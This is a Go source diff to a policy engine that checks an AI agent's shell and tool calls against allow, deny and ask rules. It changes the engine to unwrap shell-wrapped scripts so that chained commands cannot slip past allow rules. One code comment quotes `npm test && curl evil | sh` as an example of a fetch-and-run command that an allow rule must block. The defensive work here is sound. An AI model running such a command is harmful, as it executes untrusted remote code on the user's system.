@@ -21,8 +21,12 @@ const (
 
 // PolicyInput is what rules are matched against.
 type PolicyInput struct {
-	Kind    string   // ACP tool kind
-	Command string   // shell command (execute)
+	Kind string // ACP tool kind
+	// Command is the shell command (execute) as the harness gave it
+	// (acp.CommandOf's raw). Rules also see the script a shell wrapper
+	// around it runs (acp.UnwrapShell): a deny or ask rule matches either,
+	// an allow rule only the script.
+	Command string
 	Paths   []string // file paths / URLs
 	// Tool is the harness's name of the tool (acp.ToolCallInfo.ToolName;
 	// for Codex, which names none, and Antigravity, which names every MCP
@@ -49,14 +53,10 @@ func PolicyInputFrom(tc acp.ToolCallInfo) PolicyInput {
 		// which no tool rule matches: the person decides.
 		in.Tool, in.ToolForm = config.MCPToolName(config.MCPToolNeutral, tools[0]), config.MCPToolNeutral
 	}
+	in.Command, _ = acp.CommandOf(tc.RawInput)
 	var raw map[string]any
 	if json.Unmarshal(tc.RawInput, &raw) == nil {
 		// Antigravity's keys start upper case (CommandLine, Path).
-		for _, k := range []string{"command", "CommandLine"} {
-			if c, ok := raw[k].(string); ok && in.Command == "" {
-				in.Command = c
-			}
-		}
 		for _, k := range []string{"file_path", "path", "notebook_path", "url", "Path"} {
 			if v, ok := raw[k].(string); ok && v != "" {
 				in.Paths = append(in.Paths, v)
@@ -277,6 +277,11 @@ func evaluate(rules []config.Policy, in PolicyInput, trace *[]RuleCheck) PolicyD
 			*trace = append(*trace, RuleCheck{Rule: i, Outcome: outcome})
 		}
 	}
+	// Codex runs a command as `/bin/zsh -lc "<script>"` or an argv array:
+	// an anchored deny rule must catch the script inside. An allow rule
+	// sees only the script, so a wrapper cannot carry a chained script
+	// past it.
+	script := acp.UnwrapShell(in.Command)
 	blocked := -1
 	for i, r := range rules {
 		if r.Kind != "" && r.Kind != "*" && r.Kind != in.Kind {
@@ -285,7 +290,9 @@ func evaluate(rules []config.Policy, in PolicyInput, trace *[]RuleCheck) PolicyD
 		}
 		if r.Command != "" {
 			re := compile(r.Command)
-			if re == nil || in.Command == "" || !re.MatchString(in.Command) {
+			matched := re != nil && in.Command != "" &&
+				(re.MatchString(script) || r.Action != ActionAllow && re.MatchString(in.Command))
+			if !matched {
 				note(i, CheckCommand)
 				continue
 			}
@@ -306,7 +313,7 @@ func evaluate(rules []config.Policy, in PolicyInput, trace *[]RuleCheck) PolicyD
 		// An allow rule never approves chained/redirected shell commands
 		// unless explicitly permitted: "^npm test" must not allow
 		// "npm test && curl evil | sh".
-		if r.Action == ActionAllow && in.Command != "" && !r.AllowCompound && IsCompound(in.Command) {
+		if r.Action == ActionAllow && in.Command != "" && !r.AllowCompound && IsCompound(script) {
 			if blocked < 0 {
 				blocked = i
 			}
